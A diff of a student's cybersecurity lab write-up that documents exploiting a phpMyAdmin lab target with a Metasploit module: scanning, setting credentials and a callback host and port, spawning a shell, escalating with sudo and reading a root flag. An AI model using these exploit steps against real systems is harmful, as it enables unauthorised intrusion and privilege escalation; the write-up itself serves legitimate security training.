@@ -71,9 +71,61 @@ ls /home
 
 ***
 ## Another Target
+```
+sudo nmap 10.0.5.28 -sV -sC
+curl http://10.0.5.28/phpmyadmin
+```
+https://www.exploit-db.com/exploits/50457 
+
+```
+sudo msfconsole
+search phpmyadmin
+info 6
+```
+![image](https://user-images.githubusercontent.com/90120192/205464842-e502c595-03db-4466-8172-1eb94823af80.png)
+
+* 6 is exploit 50457
+```
+use 6
+show options
+set USERNAME gandalf
+set PASSWORD shallnotpass
+set RHOSTS 10.0.5.28
+set TARGETURI /phpmyadmin/
+set LHOST x.x.x.x (your wg0 ip a)
+set LPORT 4444
+show options
+save
+exploit 
+getuid 
+shell 
+id 
+pwd
+cat /etc/os-release
+```
 
 ### Deliverable 2.  Gain a foothold on Nancurinir using Metasploit.  Provide a short video or series of screenshots that document your interactions with the target via your Metasploit session(s).  
 
-Alternatively you can use metasploit on a home target such as [metasploitable2](https://docs.rapid7.com/metasploit/metasploitable-2/) or hackthebox target for this second target.  
+![image](https://user-images.githubusercontent.com/90120192/205465517-23d843d1-7e6b-4832-8ed3-d62e5fa18685.png)
 
+```
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+su gandalf
+id
+uid
+```
+
+
+```
+sudo -i 
+whoami 
+id 
+pwd
+ls
+cat root-flag.txt
+```
+
+*** 
 ### Deliverable 3.  Document Metasploit usage to include Exploit selection, Payload selection and the other SET instructions required to get your exploits and metasploit sessions to work.  Reflect on this activity and compare the relative merits of exploiting with the frameworks as compared to your hand crafted exploits.
+
+* This was easily one of the hardest labs in this course. It was simple in nature, but I ran into so many roadblocks along the way that it just became exhausting and lethargic.
